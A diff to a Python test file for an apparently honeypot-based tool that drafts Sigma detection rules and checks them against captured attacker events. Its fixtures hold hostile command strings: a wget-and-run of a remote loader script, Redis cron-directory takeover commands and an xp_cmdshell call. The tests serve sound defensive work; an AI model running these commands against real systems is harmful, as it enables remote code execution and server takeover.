@@ -79,10 +79,13 @@ def _write(reports, records):
         (sub / f"{r.id}.json").write_text(r.model_dump_json())
 
 
-def _rec(rid, ip, iocs, unverified=False, judgement="MALICIOUS"):
+def _rec(rid, ip, iocs, unverified=False, judgement="MALICIOUS", protocol="telnet",
+         command_sample=()):
     from agents.triage import Ioc, TriageRecord
 
-    return TriageRecord(kind="campaign", id=rid, protocol="sip", src_ip=ip,
+    # Indicators come from commands typed at a shell: the drafts' own log source.
+    return TriageRecord(kind="campaign", id=rid, protocol=protocol, src_ip=ip,
+                        command_sample=list(command_sample),
                         first_seen="2026-11-01T00:00:00", last_seen="2026-11-01T01:00:00",
                         auth_attempts=10, intent="TOLL_FRAUD", stage="IMPACT", skill="AUTOMATED",
                         judgement=judgement, narrative="x", unverified_source=unverified,
@@ -509,7 +512,6 @@ def sigma_validation_issues(texts: list[str]) -> list:
 
 
 def test_every_draft_kind_passes_the_sigma_library(tmp_path):
-    pytest.importorskip("sigma", reason="pySigma (dev dependency) not installed")
     from agents.detect import TAG_RE
 
     records = _ioc_records([("url", HOSTILE_URL), ("ssh_pubkey", HOSTILE_KEY),
@@ -530,7 +532,6 @@ def test_every_draft_kind_passes_the_sigma_library(tmp_path):
 
 
 def test_the_sigma_library_check_does_catch_bad_rules():
-    pytest.importorskip("sigma", reason="pySigma (dev dependency) not installed")
     from agents.detect import sigma_rule
 
     good = sigma_rule("k", "t", "d", {"product": "redis"}, None, ["SLAVEOF"], [])
@@ -541,3 +542,79 @@ def test_the_sigma_library_check_does_catch_bad_rules():
         sigma_validation_issues([yaml.safe_dump({**good, "date": "2026/13/45"})])
     dup = yaml.safe_dump({**good, "tags": ["attack.execution", "attack.execution"]})
     assert sigma_validation_issues([dup])
+
+
+# The draft is run with the sensor's own matcher against the events it was drafted from.
+
+PAYLOAD = "http://198.51.100.9/bins/loader.sh"
+
+
+def _kinds(files):
+    return {n.split("-", 1)[1].removesuffix(".yml") for n in files}
+
+
+def test_a_draft_that_matches_its_evidence_is_written(tmp_path):
+    cmd = f"cd /tmp; wget {PAYLOAD} -O l; sh l"
+    records = [_rec(f"c{i}", f"198.51.100.{80 + i}", [("url", PAYLOAD)], command_sample=[cmd])
+               for i in range(2)]
+    result, files = _drafts(tmp_path, records)
+    assert _kinds(files) == {"ioc-url"}
+    assert result["evidence_matched"] == 1 and result["evidence_refused"] == 0
+
+
+def test_a_draft_its_own_evidence_does_not_match_is_refused(tmp_path, caplog):
+    # The URL arrived in HTTP requests: a process-creation rule can never match those
+    # events on this sensor, so the draft would describe nothing it saw.
+    records = [_rec(f"c{i}", f"198.51.100.{80 + i}", [("url", PAYLOAD)], protocol="http",
+                    command_sample=[f"GET /?u={PAYLOAD}"]) for i in range(2)]
+    result, files = _drafts(tmp_path, records)
+    assert files == {} and result["evidence_refused"] == 1
+    assert "matches none of the 2 events it was drafted from" in caplog.text
+
+
+def test_a_behaviour_draft_is_checked_against_the_commands_that_raised_it(tmp_path, caplog):
+    def redis(sample):
+        return [_src(f"s{i}", f"198.51.100.{90 + i}", protocol="redis", kind="campaign",
+                     commands=1, high_signal={"redis_takeover": 1}, judgement="MALICIOUS",
+                     command_sample=sample) for i in range(2)]
+
+    result, files = _drafts(tmp_path, redis(["CONFIG SET dir /var/spool/cron", "SAVE"]))
+    assert _kinds(files) == {"signal-redis-takeover"} and result["evidence_matched"] == 1
+    # None of the sampled commands is one the rule names: refused, and the earlier file
+    # is left as it was.
+    before = dict(files)
+    result, files = _drafts(tmp_path, redis(["PING", "INFO"]))
+    assert result["evidence_refused"] == 1 and files == before
+    assert "not written: matches none" in caplog.text
+    # The relay draft is checked against the message the SMTP front end logs.
+    relay = [_src("m", "198.51.100.99", protocol="smtp", kind="campaign",
+                  high_signal={"smtp_relay_attempt": 1}, judgement="MALICIOUS")]
+    result, files = _drafts(tmp_path, relay)
+    assert "signal-smtp-relay-attempt" in _kinds(files) and result["evidence_matched"] == 1
+
+
+def test_drafts_the_sensor_cannot_evaluate_are_written_unchecked(tmp_path):
+    # A DNS rule: the sensor records no DNS queries. A behaviour draft with no sampled
+    # commands: nothing to try.
+    records = [_rec(f"c{i}", f"198.51.100.{80 + i}", [("domain", "update-cdn.example")])
+               for i in range(2)]
+    records.append(_src("p", "198.51.100.95", protocol="postgres", kind="campaign",
+                        high_signal={"sql_exec_attempt": 1}, judgement="MALICIOUS"))
+    result, files = _drafts(tmp_path, records)
+    assert _kinds(files) == {"ioc-domain", "signal-sql-exec-attempt"}
+    assert result["evidence_unchecked"] == 2 and result["evidence_refused"] == 0
+
+
+def test_check_evidence_outcomes():
+    from agents.detect import MATCHED, REFUSED, UNCHECKED, check_evidence, sigma_rule
+
+    rule = sigma_rule("k", "t", "d", {"category": "database"}, None, ["xp_cmdshell"], [])
+    hit = {"protocol": "mssql", "event": "command", "statement": "EXEC xp_cmdshell 'whoami'"}
+    miss = {**hit, "statement": "SELECT 1"}
+    assert check_evidence(rule, [miss, hit]) == (MATCHED, "")
+    assert check_evidence(rule, [miss])[0] == REFUSED
+    assert check_evidence(rule, [])[0] == UNCHECKED
+    # A rule the matcher cannot load is refused, never written unchecked.
+    broken = {**rule, "detection": {"keywords": ["x"], "condition": "nothing"}}
+    outcome, reason = check_evidence(broken, [hit])
+    assert outcome == REFUSED and "cannot load" in reason
